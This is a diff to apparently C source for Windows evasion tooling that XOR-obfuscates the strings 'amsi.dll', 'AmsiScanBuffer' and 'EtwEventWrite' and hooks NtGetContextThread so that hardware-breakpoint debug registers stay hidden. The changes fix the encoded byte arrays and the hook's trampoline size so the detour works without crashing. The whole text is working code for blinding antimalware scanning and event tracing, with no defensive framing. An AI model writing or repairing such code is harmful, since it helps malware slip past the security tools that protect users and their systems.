@@ -58,19 +58,19 @@ static char* hwbp_decrypt_str(const BYTE* enc, int len, char* buf) {
 }
 
 /* Pre-encoded strings (each byte XOR'd with 0x5A):
- * "amsi.dll"          = {0x3B,0x37,0x29,0x37,0x76,0x3E,0x36,0x36}
- * "ntdll.dll"         = {0x34,0x2E,0x3E,0x36,0x36,0x76,0x3E,0x36,0x36}
- * "AmsiScanBuffer"    = {0x1B,0x37,0x29,0x37,0x09,0x39,0x3B,0x34,0x18,0x25,0x3C,0x3C,0x3F,0x28}
- * "EtwEventWrite"     = {0x1F,0x2E,0x2D,0x1F,0x2C,0x3F,0x34,0x2E,0x0D,0x28,0x37,0x2E,0x3F}
- * "EtwEventWriteEx"   = {0x1F,0x2E,0x2D,0x1F,0x2C,0x3F,0x34,0x2E,0x0D,0x28,0x37,0x2E,0x3F,0x1F,0x2C}
- * "NtGetContextThread"= {0x14,0x2E,0x1D,0x3F,0x2E,0x19,0x3D,0x34,0x2E,0x3F,0x2C,0x2E,0x1E,0x3C,0x28,0x3F,0x3B,0x3E}
+ * "amsi.dll"          = {0x3B,0x37,0x29,0x33,0x74,0x3E,0x36,0x36}
+ * "ntdll.dll"         = {0x34,0x2E,0x3E,0x36,0x36,0x74,0x3E,0x36,0x36}
+ * "AmsiScanBuffer"    = {0x1B,0x37,0x29,0x33,0x09,0x39,0x3B,0x34,0x18,0x2F,0x3C,0x3C,0x3F,0x28}
+ * "EtwEventWrite"     = {0x1F,0x2E,0x2D,0x1F,0x2C,0x3F,0x34,0x2E,0x0D,0x28,0x33,0x2E,0x3F}
+ * "EtwEventWriteEx"   = {0x1F,0x2E,0x2D,0x1F,0x2C,0x3F,0x34,0x2E,0x0D,0x28,0x33,0x2E,0x3F,0x1F,0x22}
+ * "NtGetContextThread"= {0x14,0x2E,0x1D,0x3F,0x2E,0x19,0x35,0x34,0x2E,0x3F,0x22,0x2E,0x0E,0x32,0x28,0x3F,0x3B,0x3E}
  */
-static const BYTE ENC_AMSI_DLL[]   = {0x3B,0x37,0x29,0x37,0x76,0x3E,0x36,0x36};
-static const BYTE ENC_NTDLL[]      = {0x34,0x2E,0x3E,0x36,0x36,0x76,0x3E,0x36,0x36};
-static const BYTE ENC_ASB[]        = {0x1B,0x37,0x29,0x37,0x09,0x39,0x3B,0x34,0x18,0x25,0x3C,0x3C,0x3F,0x28};
-static const BYTE ENC_EEW[]        = {0x1F,0x2E,0x2D,0x1F,0x2C,0x3F,0x34,0x2E,0x0D,0x28,0x37,0x2E,0x3F};
-static const BYTE ENC_EEWX[]       = {0x1F,0x2E,0x2D,0x1F,0x2C,0x3F,0x34,0x2E,0x0D,0x28,0x37,0x2E,0x3F,0x1F,0x2C};
-static const BYTE ENC_NGCT[]       = {0x14,0x2E,0x1D,0x3F,0x2E,0x19,0x3D,0x34,0x2E,0x3F,0x2C,0x2E,0x1E,0x3C,0x28,0x3F,0x3B,0x3E};
+static const BYTE ENC_AMSI_DLL[]   = {0x3B,0x37,0x29,0x33,0x74,0x3E,0x36,0x36};
+static const BYTE ENC_NTDLL[]      = {0x34,0x2E,0x3E,0x36,0x36,0x74,0x3E,0x36,0x36};
+static const BYTE ENC_ASB[]        = {0x1B,0x37,0x29,0x33,0x09,0x39,0x3B,0x34,0x18,0x2F,0x3C,0x3C,0x3F,0x28};
+static const BYTE ENC_EEW[]        = {0x1F,0x2E,0x2D,0x1F,0x2C,0x3F,0x34,0x2E,0x0D,0x28,0x33,0x2E,0x3F};
+static const BYTE ENC_EEWX[]       = {0x1F,0x2E,0x2D,0x1F,0x2C,0x3F,0x34,0x2E,0x0D,0x28,0x33,0x2E,0x3F,0x1F,0x22};
+static const BYTE ENC_NGCT[]       = {0x14,0x2E,0x1D,0x3F,0x2E,0x19,0x35,0x34,0x2E,0x3F,0x22,0x2E,0x0E,0x32,0x28,0x3F,0x3B,0x3E};
 
 /**
  * Resolve a module handle with encrypted name string.
@@ -143,9 +143,16 @@ static struct {
 typedef NTSTATUS (NTAPI *NtGetContextThreadFn)(HANDLE ThreadHandle, PCONTEXT Context);
 
 static NtGetContextThreadFn pOrigNtGetCtxThread = NULL;
-static BYTE g_ngct_original_bytes[16] = {0};   /* saved prologue */
-static BYTE* g_ngct_func_addr = NULL;           /* function address */
-static BYTE* g_ngct_trampoline = NULL;           /* trampoline buffer */
+/* We write a 14-byte absolute JMP: FF 25 00 00 00 00 + 8-byte addr.
+ * The trampoline must save exactly 14 bytes to execute them before jumping
+ * back to original+14. Saving fewer bytes causes a crash because the
+ * trampoline jumps back into the middle of our hook payload. */
+#define HOOK_JMP_SIZE  14          /* size of our abs JMP patch */
+#define TRAMP_SAVE_SZ  HOOK_JMP_SIZE  /* bytes saved from original */
+
+static BYTE  g_ngct_original_bytes[HOOK_JMP_SIZE] = {0}; /* saved prologue (exactly 14 bytes) */
+static BYTE* g_ngct_func_addr   = NULL;           /* address of NtGetContextThread */
+static BYTE* g_ngct_trampoline  = NULL;            /* executable trampoline buffer */
 
 /**
  * Our NtGetContextThread detour.
@@ -212,27 +219,48 @@ static int install_dr_concealment_hook(void) {
         NULL, 64, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
     if (!g_ngct_trampoline) return -3;
 
-    /* Copy original prologue (we need at least 5 bytes for the JMP).
-     * On x64 ntdll, NtGetContextThread starts with:
-     *   4C 8B D1     mov r10, rcx    (3 bytes)
-     *   B8 xx xx 00 00  mov eax, SSN  (5 bytes)
-     * So first 8 bytes is safe to relocate. We copy 8. */
-    memcpy(g_ngct_original_bytes, g_ngct_func_addr, 8);
-    memcpy(g_ngct_trampoline, g_ngct_func_addr, 8);
+    /* Copy original prologue — exactly HOOK_JMP_SIZE (14) bytes.
+     *
+     * WHY 14 bytes, not 8:
+     *   Our hook writes a 14-byte absolute JMP:
+     *     FF 25 00 00 00 00   (JMP [RIP+0]  — 6 bytes)
+     *     xx xx xx xx xx xx xx xx  (8-byte target addr)
+     *   If we only save 8 bytes, bytes 8-13 are destroyed and NOT in the
+     *   trampoline. When hooked code runs the trampoline (8 saved bytes)
+     *   it then JMPs to original+8 — which is now INSIDE our 14-byte patch
+     *   (specifically at the target address field). CPU interprets the 8-byte
+     *   address as instructions → instant crash.
+     *
+     * On x64 ntdll, NtGetContextThread prologue:
+     *   4C 8B D1        mov r10, rcx    (3 bytes)
+     *   B8 xx xx 00 00  mov eax, SSN   (5 bytes)
+     *   E9/CC ...       (syscall or hook) (varies)
+     * 14 bytes covers the first two instructions plus any padding safely.
+     *
+     * NOTE: These are not RIP-relative instructions, so no fixup needed. */
+    memcpy(g_ngct_original_bytes, g_ngct_func_addr, TRAMP_SAVE_SZ);
+    memcpy(g_ngct_trampoline,     g_ngct_func_addr, TRAMP_SAVE_SZ);
 
-    /* Write JMP from trampoline back to original+8 */
-    g_ngct_trampoline[8] = 0xFF;  /* JMP [rip+0] */
-    g_ngct_trampoline[9] = 0x25;
-    *(DWORD*)(g_ngct_trampoline + 10) = 0;  /* RIP-relative offset = 0 */
-    *(uintptr_t*)(g_ngct_trampoline + 14) = (uintptr_t)(g_ngct_func_addr + 8);
+    /* Write JMP from trampoline back to original+HOOK_JMP_SIZE.
+     * The trampoline layout:
+     *   [0  .. 13] : copy of original bytes (TRAMP_SAVE_SZ)
+     *   [14 .. 19] : FF 25 00 00 00 00  (JMP [RIP+0])
+     *   [20 .. 27] : 8-byte address of original+14 */
+    g_ngct_trampoline[TRAMP_SAVE_SZ + 0] = 0xFF;
+    g_ngct_trampoline[TRAMP_SAVE_SZ + 1] = 0x25;
+    *(DWORD*)(g_ngct_trampoline + TRAMP_SAVE_SZ + 2) = 0;  /* RIP+0 */
+    *(uintptr_t*)(g_ngct_trampoline + TRAMP_SAVE_SZ + 6) =
+        (uintptr_t)(g_ngct_func_addr + HOOK_JMP_SIZE);  /* back to original+14 */
 
     /* Make trampoline executable */
     DWORD old;
     VirtualProtect(g_ngct_trampoline, 64, PAGE_EXECUTE_READ, &old);
 
-    /* Now hook the original function: write JMP to our detour */
+    /* PAGE_EXECUTE_READWRITE because NtGetContextThread and NtProtectVirtualMemory
+     * may share the same 4KB page in ntdll's .text. PAGE_READWRITE would make
+     * NtProtectVirtualMemory non-executable → DEP crash on the restore call. */
     DWORD old_prot;
-    if (!VirtualProtect(g_ngct_func_addr, 16, PAGE_READWRITE, &old_prot)) {
+    if (!VirtualProtect(g_ngct_func_addr, 16, PAGE_EXECUTE_READWRITE, &old_prot)) {
         VirtualFree(g_ngct_trampoline, 0, MEM_RELEASE);
         g_ngct_trampoline = NULL;
         return -4;
@@ -258,13 +286,13 @@ static int install_dr_concealment_hook(void) {
 static void remove_dr_concealment_hook(void) {
     if (!g_hwbp.dr_hook_active || !g_ngct_func_addr) return;
 
-    /* Restore original function bytes */
+    /* Restore original function bytes — all HOOK_JMP_SIZE (14) of them.
+     * The previous code only restored 8 bytes, leaving bytes 8-13 as NOPs
+     * instead of their original values. Now we restore the full 14 saved bytes. */
     DWORD old_prot, tmp;
-    if (VirtualProtect(g_ngct_func_addr, 16, PAGE_READWRITE, &old_prot)) {
-        memcpy(g_ngct_func_addr, g_ngct_original_bytes, 8);
-        /* Zero the remaining overwritten bytes (6 bytes of the abs jmp target) */
-        memset(g_ngct_func_addr + 8, 0x90, 6);  /* NOP pad */
-        VirtualProtect(g_ngct_func_addr, 16, old_prot, &tmp);
+    if (VirtualProtect(g_ngct_func_addr, HOOK_JMP_SIZE, PAGE_EXECUTE_READWRITE, &old_prot)) {
+        memcpy(g_ngct_func_addr, g_ngct_original_bytes, HOOK_JMP_SIZE);
+        VirtualProtect(g_ngct_func_addr, HOOK_JMP_SIZE, old_prot, &tmp);
     }
 
     /* Free trampoline */
